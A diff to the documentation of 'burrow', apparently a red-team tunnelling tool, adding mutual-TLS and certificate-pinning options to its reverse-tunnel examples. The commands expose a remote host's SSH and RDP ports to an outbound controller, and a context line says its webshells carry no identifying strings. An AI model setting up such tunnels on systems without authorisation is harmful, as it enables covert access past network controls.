@@ -518,17 +518,23 @@ Webshells contain no identifying comments or tool-specific strings. The key is e
 **Best for:** When the target can't accept inbound connections, but can connect outbound to you
 **Inspired by:** [chisel](https://github.com/jpillora/chisel) reverse tunnel architecture, [ngrok](https://ngrok.com) — easy reverse tunnel concept
 
-The reverse tunnel agent connects out to your controller address, and the controller forwards connections to a local target. Uses exponential backoff for reconnection and keepalive heartbeats to detect dead connections.
+The reverse tunnel agent connects out to your controller address, and the controller forwards connections to a local target. The control channel requires TLS 1.2 or newer with mutual authentication: the controller verifies the connector's CA chain and full certificate fingerprint, while the connector pins the controller's full certificate fingerprint. Uses exponential backoff for reconnection and keepalive heartbeats to detect dead connections.
 
 ```bash
-# On the controller host
-burrow tunnel reverse --listen 0.0.0.0:8443 --expose 127.0.0.1:2222
+# On the controller host: trust the connector CA and pin its certificate
+burrow tunnel reverse --listen 0.0.0.0:8443 --expose 127.0.0.1:2222 \
+  --cert server.pem --key server-key.pem --client-ca ca.pem \
+  --client-fp FULL_CONNECTOR_SHA256_FINGERPRINT
 
-# On the remote host (connects outbound to the controller)
-burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:22
+# On the remote host: present the client certificate and pin the controller
+burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:22 \
+  --client-cert agent.pem --client-key agent-key.pem \
+  --fp FULL_CONTROLLER_SHA256_FINGERPRINT
 
 # With reconnection limits
-burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:3389 --max-retries 20
+burrow tunnel reverse -c controller.example.com:8443 -r 127.0.0.1:3389 \
+  --client-cert agent.pem --client-key agent-key.pem \
+  --fp FULL_CONTROLLER_SHA256_FINGERPRINT --max-retries 20
 ```
 
 ---
